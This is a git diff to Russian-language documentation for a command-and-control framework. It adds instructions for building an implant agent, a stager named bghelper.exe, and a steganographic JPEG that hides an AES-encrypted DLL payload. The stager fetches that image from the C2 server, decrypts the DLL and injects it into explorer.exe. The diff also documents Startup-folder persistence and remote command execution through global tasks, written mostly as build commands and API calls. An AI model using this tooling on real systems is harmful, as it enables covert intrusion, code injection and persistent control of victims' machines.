@@ -112,6 +112,10 @@ persist <id> <exe_path>
 Через PowerShell агента создаёт ярлык `.lnk` на указанный файл в Startup
 пользователя. Сработает при следующем логине.
 
+То же самое есть в веб-консоли: выберите агента → блок **Persistence (Startup)**
+→ укажите путь к exe → **В Startup**. API:
+`POST /api/agents/<id>/task` с `{"type":"persist","path":"C:\\Windows\\Temp\\agent.exe"}`.
+
 ### 2.8. Глобальные задачи
 
 ```
@@ -139,7 +143,9 @@ stage deploy <id>          поставить агенту stage_url на /img/l
 ### 2.10. Сборка бинарей из консоли
 
 ```
-build agent <host> <port>                       собрать agent.exe + agent.dll под этот C2
+build agent <host> <port> [dll|exe|both]        собрать агент (по умолчанию оба)
+build stager <host> <port> [out] [path] [target] собрать bghelper.exe
+build image [payload]                           собрать staging image (test.jpg)
 build dropper <stager|beacon> <host> <port> <payload> [shellcode]
 ```
 См. раздел «Сборка» ниже.
@@ -191,11 +197,64 @@ exit          выход
 
 ## 4. Сборка
 
+### 4.0. Единый helper (`build.py`)
+
+В корне репозитория есть `build.py` — каждая часть собирается отдельной
+командой:
+
+```bash
+# 1) Агент: только reflective DLL, только EXE или оба
+python3 build.py agent --host 192.168.0.104 --port 8443 --target dll
+python3 build.py agent --host 192.168.0.104 --port 8443 --target exe
+python3 build.py agent --host 192.168.0.104 --port 8443 --target both
+
+# 2) Стейджер (bghelper.exe)
+python3 build.py stager --host 192.168.0.104 --port 8443 \
+    --path /img/logo.jpg --target explorer.exe --out bghelper.exe
+
+# 3) Staging image: payload -> AES-CBC -> JPEG с маркером <<PAYLOAD>>
+python3 build.py image --payload agent.dll
+# или свой файл / свой cover / свой output:
+python3 build.py image --payload beacon/builds/agents/agent.dll \
+    --cover server/cmd/staging/cover.jpg --out /tmp/stage.jpg
+
+# Всё сразу: agent.dll+agent.exe, bghelper.exe, image из agent.dll
+python3 build.py all --host 192.168.0.104 --port 8443
+```
+
+По умолчанию `build.py image` обновляет `server/cmd/staging/payload.bin`,
+`cover.jpg` и `test.jpg` (сервер сразу отдаёт новый `/img/logo.jpg`). Если
+указан только `--out`, файл пишется в указанное место, staging не трогается.
+Для сборки image нужен Python-пакет `cryptography` (или `pycryptodome`).
+
+**Важно:** в image для `bghelper.exe` кладётся именно `agent.dll` (или другой
+DLL/shellcode payload), а не сам `bghelper.exe`. `bghelper.exe` — отдельный
+стейджер, который запускается на цели, скачивает image и инжектит оттуда DLL.
+
+В веб-консоли на вкладке **Build** теперь три независимых блока:
+1. **Агент** — выбор `dll` / `exe` / `both` и скачивание результата.
+2. **Стейджер** — параметры `bghelper.exe` и скачивание.
+3. **Staging image** — выбор источника payload (`agent.dll`, `agent.exe`,
+   текущий `payload.bin` или загрузка своего файла), сборка и скачивание
+   `test.jpg`.
+
+API:
+- `POST /api/build/agent` (`{host, port, target}`) и
+  `GET /api/build/agent/file?name=agent.dll`
+- `POST /api/build/stager` и `GET /api/build/stager/file?name=bghelper.exe`
+- `POST /api/build/image` (`{payload}`) и `GET /api/stage/file?name=output`
+- `GET /api/build/job?id=<job_id>` — статус и живой вывод сборки
+
+По умолчанию `POST /api/build/{agent,stager,image}` запускает сборку в фоне и
+сразу возвращает `{"ok":true,"job_id":"...","status":"running"}`; веб-консоль
+опрашивает `/api/build/job` и показывает вывод по мере сборки. Для старых
+скриптов можно добавить `?sync=1`, чтобы дождаться результата в одном запросе.
+
 ### 4.1. Агент
 
-**Общая точка входа** — `beacon/build_agent.py <host> <port>`:
+**Общая точка входа** — `beacon/build_agent.py <host> <port> [--target dll|exe|both]`:
 1. генерит `beacon/core/AgentConfig.h` (IP/порт C2), обфусцированные;
-2. собирает `agent.dll` + `agent.exe`.
+2. собирает выбранные цели (`agent.dll`, `agent.exe` или оба).
 
 Где собирать:
 
@@ -207,6 +266,7 @@ exit          выход
 ```bash
 # конфиг + сборка (авто-выбор Windows/Linux/Docker)
 python3 beacon/build_agent.py 192.168.0.104 8443
+python3 beacon/build_agent.py 192.168.0.104 8443 --target dll
 
 # только конфиг
 python3 beacon/build_config.py --host 192.168.0.104 --port 8443
@@ -263,12 +323,41 @@ python3 loader/dropper/build_dropper.py --mode stager \
 ### 4.3. Стейджер (`bghelper.exe`)
 
 ```bash
-# Windows:
-python loader/exe_stager/build.py --host 192.168.0.104 --port 8443 \
+# Windows (debug_build.bat) или Linux (build_linux.py, нужен xwin):
+python3 loader/exe_stager/build.py --host 192.168.0.104 --port 8443 \
     --path /img/logo.jpg --target explorer.exe
+# или через единый helper:
+python3 build.py stager --host 192.168.0.104 --port 8443
 # → loader/exe_stager/builds/bghelper.exe
 ```
 `bghelper` качает `/img/logo.jpg`, расшифровывает DLL, инжектит в `explorer.exe`.
+
+Также стейджер можно собрать из веб-консоли: вкладка **Build** → блок
+**2. Стейджер** (host/port берутся из блока «Параметры C2», задаются stage path,
+target process и имя выходного файла; после сборки доступна кнопка скачивания).
+API: `POST /api/build/stager` и `GET /api/build/stager/file?name=bghelper.exe`.
+
+### 4.4. Staging image (`test.jpg`)
+
+Сборка картинки из payload без запуска сервера:
+
+```bash
+python3 build.py image --payload agent.dll
+# payload.bin + cover.jpg + test.jpg обновятся в server/cmd/staging
+python3 build.py image --payload beacon/builds/agents/agent.dll --out /tmp/stage.jpg
+```
+
+Из консоли сервера:
+```
+C2> build image beacon/builds/agents/agent.dll
+# эквивалент:
+C2> stage payload beacon/builds/agents/agent.dll
+C2> stage build
+```
+
+Формат: `cover.jpg + <<PAYLOAD>> + base64(JSON{key,iv,blob})`, где `blob` —
+AES-256-CBC (PKCS7) от payload, `key`/`iv` — случайные. Именно этот формат
+ожидает `bghelper.exe` (`ExtractShellCode`).
 
 ---
 
@@ -298,13 +387,15 @@ cd loader/dropper && python3 -m http.server 8889 --bind 192.168.0.104
 
 ### 5.3. Доставить агент через стейджинг (без дроппера)
 ```
-C2> stage payload beacon/builds/agents/agent.dll
-C2> stage build
+C2> build agent 192.168.0.104 8443 dll
+C2> build stager 192.168.0.104 8443
+C2> build image beacon/builds/agents/agent.dll
 # раздать картинку: запустить bghelper.exe на цели, либо
 C2> stage deploy <agent_id>     # если агент уже есть
 ```
 Или вручную: положить `bghelper.exe` на цель и запустить — он сам скачает
-`/img/logo.jpg` с C2 и инжектит DLL.
+`/img/logo.jpg` с C2 и инжектит DLL. В веб-консоли то же самое делается
+по шагам на вкладке **Build** (блоки 1 → 2 → 3).
 
 ### 5.4. Управление после коллбэка
 ```
@@ -321,8 +412,10 @@ C2> global add {"shell":{"action":"exec","data":"whoami"}}
 | Что | Где задаётся | Параметры |
 |---|---|---|
 | IP/порт агента (C2) | `build agent <host> <port>` → `AgentConfig.h` | `LHOST`, `LPORT` |
+| Что собирать у агента | `--target dll|exe|both` | `agent.dll`, `agent.exe` |
 | Откуда дроппер качает payload | `build dropper ... <host> <port>` | URL `http://host:port/payload.bin` |
 | Откуда bghelper качает DLL | `exe_stager/build.py --host --port --path` | staging URL |
+| Payload для staging image | `build.py image --payload <file>` | AES-CBC + marker `<<PAYLOAD>>` |
 | Стейдж-эндпоинт на сервере | константа `/img/logo.jpg` | `stage.Handler` |
 
 ---
